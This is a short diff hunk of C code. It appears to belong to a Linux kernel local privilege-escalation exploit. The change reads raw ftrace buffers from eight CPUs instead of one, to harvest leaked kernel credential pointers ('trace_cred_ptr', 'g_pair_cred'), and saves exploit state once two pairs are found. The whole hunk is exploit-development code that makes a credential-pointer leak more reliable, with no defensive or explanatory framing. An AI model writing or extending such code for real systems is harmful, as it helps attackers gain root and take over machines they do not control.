@@ -2040,16 +2040,18 @@ int main(int argc, char **argv) {
                        (int)c, hn);
         }
         trace_wr(TR_PATH "/tracing_on", "0");
-        long n = trace_read_cpu(cpu, raw, TRACE_BUF_BYTES);
-
-        if (n > 0) {
+        /* Read trace from all CPUs (--cpu 0-7): trace_pipe_raw is per-CPU. */
+        for (int _rc = 0; _rc < 8; _rc++) {
+            long n = trace_read_cpu(_rc, raw, TRACE_BUF_BYTES);
+            if (n <= 0) continue;
             (void)trace_cred_ptr(raw, n, (int)c);
-            printf("[*] trace pairs=%d\n", g_npairs);
+            printf("[*] trace cpu=%d pairs=%d\n", _rc, g_npairs);
             if (hello_ok && g_npairs >= 2) {
                 R = g_pair_cred[0];
                 child = c;
                 go = g;
                 st = s;
+                break;
             }
         }
     }
